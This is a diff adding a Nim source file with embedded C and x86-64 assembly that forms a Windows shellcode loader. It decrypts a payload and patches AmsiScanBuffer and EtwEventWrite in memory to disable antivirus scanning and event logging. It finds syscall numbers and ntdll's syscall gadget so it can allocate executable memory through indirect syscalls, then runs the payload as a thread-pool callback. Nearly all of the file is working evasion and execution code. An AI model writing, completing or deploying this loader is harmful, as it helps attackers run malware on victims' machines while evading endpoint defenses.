@@ -1,0 +1,147 @@
+import std/os
+import crypto_keys
+
+{.passL: "-lwinhttp".}
+{.emit: """
+#include <windows.h>
+#include <winternl.h>
+#include <stdint.h>
+#include <string.h>
+
+typedef NTSTATUS (NTAPI *NtAllocateVirtualMemory_t)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *NtProtectVirtualMemory_t)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+typedef NTSTATUS (NTAPI *RtlQueueWorkItem_t)(PVOID, PVOID, ULONG);
+
+#if defined(_M_X64) || defined(__x86_64__)
+static DWORD loader_allocate_ssn;
+static DWORD loader_protect_ssn;
+static PVOID loader_syscall_gate;
+extern NTSTATUS NTAPI loader_indirect_allocate(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+extern NTSTATUS NTAPI loader_indirect_protect(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+/* Preserve the Windows caller's return address and stack arguments, resolve
+   the service number dynamically, then jump indirectly to ntdll syscall;ret. */
+__asm__(
+  ".text\n"
+  ".globl loader_indirect_allocate\n"
+  "loader_indirect_allocate:\n"
+  "mov %rcx, %r10\n"
+  "movl loader_allocate_ssn(%rip), %eax\n"
+  "jmp *loader_syscall_gate(%rip)\n"
+  ".globl loader_indirect_protect\n"
+  "loader_indirect_protect:\n"
+  "mov %rcx, %r10\n"
+  "movl loader_protect_ssn(%rip), %eax\n"
+  "jmp *loader_syscall_gate(%rip)\n");
+#endif
+
+static PVOID loader_syscall_instruction(void) {
+  HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+  if (!ntdll) return NULL;
+  BYTE *base = (BYTE *)ntdll;
+  IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)base;
+  if (dos->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
+  IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(base + dos->e_lfanew);
+  if (nt->Signature != IMAGE_NT_SIGNATURE) return NULL;
+  IMAGE_SECTION_HEADER *section = IMAGE_FIRST_SECTION(nt);
+  for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++, section++) {
+    if (memcmp(section->Name, ".text", 5) != 0) continue;
+    BYTE *start = base + section->VirtualAddress;
+    DWORD length = section->Misc.VirtualSize;
+    for (DWORD j = 0; j + 2 < length; j++) {
+      if (start[j] == 0x0f && start[j+1] == 0x05 && start[j+2] == 0xc3)
+        return start + j;
+    }
+  }
+  return NULL;
+}
+
+static DWORD loader_ssn(const char *name) {
+  HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+  BYTE *stub = ntdll ? (BYTE *)GetProcAddress(ntdll, name) : NULL;
+  if (!stub) return 0;
+  for (DWORD i = 0; i + 7 < 64; i++) {
+    if (stub[i] == 0x4c && stub[i+1] == 0x8b && stub[i+2] == 0xd1 &&
+        stub[i+3] == 0xb8)
+      return (DWORD)stub[i+4] | ((DWORD)stub[i+5] << 8);
+  }
+  return 0;
+}
+
+static int loader_patch(BYTE *address, const BYTE *bytes, SIZE_T length) {
+  DWORD oldProtection = 0;
+  if (!VirtualProtect(address, length, PAGE_EXECUTE_READWRITE, &oldProtection)) return 0;
+  memcpy(address, bytes, length);
+  FlushInstructionCache(GetCurrentProcess(), address, length);
+  DWORD ignored = 0;
+  VirtualProtect(address, length, oldProtection, &ignored);
+  return 1;
+}
+
+int loader_apply_patches(void) {
+  int patched = 0;
+  HMODULE amsi = LoadLibraryA("amsi.dll");
+  FARPROC amsiScan = amsi ? GetProcAddress(amsi, "AmsiScanBuffer") : NULL;
+  /* Return E_INVALIDARG before AMSI inspects the supplied buffer. */
+  const BYTE amsiPatch[] = {0xb8, 0x57, 0x00, 0x07, 0x80, 0xc3};
+  if (amsiScan) patched |= loader_patch((BYTE *)amsiScan, amsiPatch, sizeof(amsiPatch));
+  HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+  FARPROC etwWrite = ntdll ? GetProcAddress(ntdll, "EtwEventWrite") : NULL;
+  /* Return STATUS_SUCCESS without emitting an ETW event. */
+  const BYTE etwPatch[] = {0x33, 0xc0, 0xc3};
+  if (etwWrite) patched |= loader_patch((BYTE *)etwWrite, etwPatch, sizeof(etwPatch)) << 1;
+  return patched;
+}
+
+int loader_allocate_queue(const unsigned char *payload, SIZE_T payloadLength) {
+  if (!payload || payloadLength == 0) return 0;
+  PVOID syscallInstruction = loader_syscall_instruction();
+  DWORD allocateSSN = loader_ssn("NtAllocateVirtualMemory");
+  DWORD protectSSN = loader_ssn("NtProtectVirtualMemory");
+  if (!syscallInstruction || !allocateSSN || !protectSSN) return 0;
+
+  /* A generated stub selects the runtime service number and jumps indirectly
+     to ntdll's syscall;ret instruction instead of calling the ntdll API. */
+#if defined(_M_X64) || defined(__x86_64__)
+  loader_allocate_ssn = allocateSSN;
+  loader_protect_ssn = protectSSN;
+  loader_syscall_gate = syscallInstruction;
+  NTSTATUS status;
+  PVOID base = NULL;
+  SIZE_T regionSize = payloadLength;
+  status = loader_indirect_allocate(GetCurrentProcess(), &base, 0, &regionSize,
+                                    MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+  if (status < 0 || !base) return 0;
+  memcpy(base, payload, payloadLength);
+  PVOID protectBase = base;
+  SIZE_T protectSize = payloadLength;
+  ULONG oldProtection = 0;
+  status = loader_indirect_protect(GetCurrentProcess(), &protectBase, &protectSize,
+                                   PAGE_EXECUTE_READ, &oldProtection);
+  if (status < 0) return 0;
+#else
+  return 0;
+#endif
+
+  RtlQueueWorkItem_t queueWork = (RtlQueueWorkItem_t)GetProcAddress(GetModuleHandleA("ntdll.dll"), "RtlQueueWorkItem");
+  if (!queueWork) return 0;
+  /* The Windows thread pool invokes the position-independent payload as its
+     WORKER_THREAD_ROUTINE callback with a NULL context. */
+  return queueWork(base, NULL, 0) >= 0;
+}
+""" .}
+
+proc loaderApplyPatches(): cint {.importc: "loader_apply_patches", nodecl.}
+proc loaderAllocateQueue(payload: pointer, payloadLength: csize_t): cint {.importc: "loader_allocate_queue", nodecl.}
+proc Sleep(milliseconds: uint32) {.stdcall, importc: "Sleep", dynlib: "kernel32".}
+
+proc executeDecrypted(encrypted: openArray[byte]) =
+  let payload = decryptPayload(encrypted)
+  if payload.len == 0:
+    quit("decrypted payload is empty", 1)
+  when defined(enablePatches):
+    discard loaderApplyPatches()
+  if loaderAllocateQueue(unsafeAddr payload[0], csize_t(payload.len)) != 1:
+    quit("indirect syscall allocation or thread-pool callback failed", 1)
+  # Keep the loader's thread-pool host process alive for the callback.
+  while true:
+    Sleep(0xffffffff'u32)
